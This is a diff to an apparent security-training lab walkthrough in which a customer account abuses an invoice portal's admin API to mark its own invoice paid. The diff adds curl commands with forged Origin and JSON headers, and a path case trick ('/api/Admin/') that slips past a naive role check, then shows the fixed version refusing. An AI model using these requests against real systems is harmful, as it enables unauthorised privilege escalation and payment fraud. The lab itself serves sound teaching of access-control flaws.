@@ -55,10 +55,12 @@ curl -s -b ~/portal.jar http://portal:3000/v/vertical-admin-api/vulnerable/porta
 ```
 
 `api/admin/invoices/${n}/paid`: the back office's Mark paid, with the invoice number in the path.
-Call it for Anna's own invoice:
+The API takes only what the portal's own script sends, the portal's `Origin` and a JSON body, so that
+no other site's form can use a signed-in admin's session. That stops cross-site requests, not Anna:
+curl sends both headers (`--json '{}'` is a JSON POST). Call it for Anna's own invoice:
 
 ```attacker-terminal
-curl -s -b ~/portal.jar -w '\n' -X POST http://portal:3000/v/vertical-admin-api/vulnerable/api/admin/invoices/NV-2021-0192/paid
+curl -s -b ~/portal.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/vulnerable/api/admin/invoices/NV-2021-0192/paid
 ```
 
 `{"number":"NV-2021-0192","status":"paid"}`. Look at her invoices:
@@ -87,14 +89,14 @@ curl -s -c ~/portal-naive.jar -o /dev/null -X POST http://portal:3000/v/vertical
 and send the same request:
 
 ```attacker-terminal
-curl -s -b ~/portal-naive.jar -w '\n' -X POST http://portal:3000/v/vertical-admin-api/naive/api/admin/invoices/NV-2021-0192/paid
+curl -s -b ~/portal-naive.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/naive/api/admin/invoices/NV-2021-0192/paid
 ```
 
 `{"error":"Admins only."}`, and the trace shows "role check: … anna.berg is a customer → refused".
 Now write one letter in upper case:
 
 ```attacker-terminal
-curl -s -b ~/portal-naive.jar -w '\n' -X POST http://portal:3000/v/vertical-admin-api/naive/api/Admin/invoices/NV-2021-0192/paid
+curl -s -b ~/portal-naive.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/naive/api/Admin/invoices/NV-2021-0192/paid
 ```
 
 `{"number":"NV-2021-0192","status":"paid"}`. `/api/Admin/` doesn't start with `/api/admin/`, so the
@@ -112,11 +114,11 @@ curl -s -c ~/portal-fixed.jar -o /dev/null -X POST http://portal:3000/v/vertical
 and send both requests:
 
 ```attacker-terminal
-curl -s -b ~/portal-fixed.jar -w '\n' -X POST http://portal:3000/v/vertical-admin-api/fixed/api/admin/invoices/NV-2021-0192/paid
+curl -s -b ~/portal-fixed.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/fixed/api/admin/invoices/NV-2021-0192/paid
 ```
 
 ```attacker-terminal
-curl -s -b ~/portal-fixed.jar -w '\n' -X POST http://portal:3000/v/vertical-admin-api/fixed/api/Admin/invoices/NV-2021-0192/paid
+curl -s -b ~/portal-fixed.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/fixed/api/Admin/invoices/NV-2021-0192/paid
 ```
 
 Both answer `{"error":"Admins only."}`, and so would `API/ADMIN`: the role check is on the route
